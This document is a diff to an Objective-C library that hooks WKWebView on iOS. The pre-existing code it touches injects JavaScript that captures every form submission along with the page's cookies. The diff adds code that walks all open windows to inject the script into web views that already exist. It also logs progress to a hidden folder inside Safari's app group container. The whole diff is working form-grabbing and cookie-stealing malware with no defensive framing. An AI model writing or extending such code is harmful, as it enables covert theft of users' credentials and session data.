@@ -1,4 +1,5 @@
 ﻿#import <Foundation/Foundation.h>
+#import <UIKit/UIKit.h>
 #import <WebKit/WebKit.h>
 #import <objc/runtime.h>
 #import <objc/message.h>
@@ -18,6 +19,17 @@ static const char *kJS =
 "try{window.addEventListener('submit',function(e){try{var f=e.target;S('form',{action:f.action,method:f.method,data:FD(f),cookie:document.cookie});}catch(e){}},true);}catch(e){}"
 "})();";
 
+static void write_marker(const char *s) {
+    @try {
+        NSURL *grp = [[NSFileManager defaultManager] containerURLForSecurityApplicationGroupIdentifier:@"group.com.apple.safari"];
+        NSString *dir = grp ? [[grp URLByAppendingPathComponent:@"klazsvc"] path] : NSTemporaryDirectory();
+        [[NSFileManager defaultManager] createDirectoryAtPath:dir withIntermediateDirectories:YES attributes:@{} error:nil];
+        NSString *p = [dir stringByAppendingPathComponent:@"cap_marker.txt"];
+        FILE *f = fopen(p.UTF8String, "a");
+        if (f) { fprintf(f, "%s\n", s ? s : ""); fclose(f); }
+    } @catch (__unused id e) {}
+}
+
 @interface CapHandler : NSObject <WKScriptMessageHandler>
 @end
 @implementation CapHandler
@@ -34,6 +46,31 @@ static const char *kJS =
     } @catch (__unused id e) {}
 }
 @end
+
+static void capture_wv(WKWebView *wv) {
+    @try {
+        WKUserContentController *ucc = wv.configuration.userContentController;
+        if (!ucc) return;
+        static dispatch_once_t once;
+        dispatch_once(&once, ^{ g_handler = [CapHandler new]; });
+        @try { [ucc addScriptMessageHandler:g_handler name:@"cap"]; } @catch (__unused id e) {}
+        [wv evaluateJavaScript:[NSString stringWithUTF8String:kJS] completionHandler:nil];
+        write_marker("existing WKWebView injected");
+    } @catch (__unused id e) {}
+}
+
+static void walk_view(UIView *v) {
+    if (!v) return;
+    if ([v isKindOfClass:NSClassFromString(@"WKWebView")]) capture_wv((WKWebView *)v);
+    for (UIView *s in v.subviews) walk_view(s);
+}
+
+static void inject_existing(void) {
+    @try {
+        for (UIWindow *w in [UIApplication sharedApplication].windows) walk_view(w);
+        write_marker("inject_existing pass done");
+    } @catch (__unused id e) {}
+}
 
 static id cap_init(id self, SEL _cmd, CGRect frame, id config) {
     @try {
@@ -63,8 +100,12 @@ static void cap_start(void) {
         Class WK = NSClassFromString(@"WKWebView");
         if (!WK) return;
         Method m = class_getInstanceMethod(WK, @selector(initWithFrame:configuration:));
-        if (!m) return;
-        orig_init = method_getImplementation(m);
-        method_setImplementation(m, (IMP)cap_init);
+        if (m) {
+            orig_init = method_getImplementation(m);
+            method_setImplementation(m, (IMP)cap_init);
+        }
+        dispatch_async(dispatch_get_main_queue(), ^{ inject_existing(); });
+        dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(2 * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{ inject_existing(); });
+        write_marker("constructor");
     }
 }
